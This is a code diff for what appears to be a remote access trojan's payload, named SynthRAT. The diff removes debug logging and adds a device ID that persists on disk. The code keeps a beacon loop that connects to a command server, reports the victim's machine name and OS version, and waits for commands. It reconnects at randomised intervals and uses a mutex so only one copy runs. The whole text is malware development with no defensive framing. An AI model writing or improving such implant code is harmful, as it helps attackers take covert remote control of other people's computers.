@@ -10,33 +10,48 @@ namespace SynthRAT.Payload
         private const string Host = BuildProps.ServerHost;
         private const int    Port = BuildProps.ServerPort;
 
-        // Uncomment for debugging — writes to %TEMP%\synthrat.log
-        // private static void Log(string msg)
-        // {
-        //     try { File.AppendAllText(Path.Combine(Path.GetTempPath(), "synthrat.log"),
-        //         $"{DateTime.Now:HH:mm:ss} {msg}\n"); } catch { }
-        // }
+        private static string GetOrCreateDeviceId()
+        {
+            try
+            {
+                var dir = Path.Combine(
+                    Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData),
+                    "SynthRAT");
+                Directory.CreateDirectory(dir);
+                var path = Path.Combine(dir, "device_id.txt");
+                if (File.Exists(path))
+                {
+                    var existing = File.ReadAllText(path).Trim();
+                    if (!string.IsNullOrEmpty(existing)) return existing;
+                }
+                var id = Guid.NewGuid().ToString();
+                File.WriteAllText(path, id);
+                return id;
+            }
+            catch
+            {
+                // Fallback — in-memory per-process ID
+                return Guid.NewGuid().ToString();
+            }
+        }
 
         private static async Task<int> Main(string[] args)
         {
             using var mutex = new Mutex(true, "Global\\SynthRAT_Payload", out bool isFirst);
             if (!isFirst) return 0;
 
+            var deviceId = GetOrCreateDeviceId();
             using var cts = new CancellationTokenSource();
             var rng = new Random();
             while (!cts.IsCancellationRequested)
             {
                 try
                 {
-                    // Log($"Connecting to {Host}:{Port}");
                     using var client = new ProtocolClient(Host, Port);
                     await client.ConnectAsync(cts.Token);
-                    // Log("Connected");
                     await client.SendAsync(
-                        $"DEVICE|{Guid.NewGuid()}|Windows|{Environment.MachineName}|{Environment.OSVersion.VersionString}|0");
-                    // Log("Device info sent");
+                        $"DEVICE|{deviceId}|Windows|{Environment.MachineName}|{Environment.OSVersion.VersionString}|0");
                     await client.RunAsync(cts.Token);
-                    // Log("Connection closed");
                 }
                 catch { /* retry */ }
                 await Task.Delay(TimeSpan.FromSeconds(30 + rng.Next(0, 30)), cts.Token);
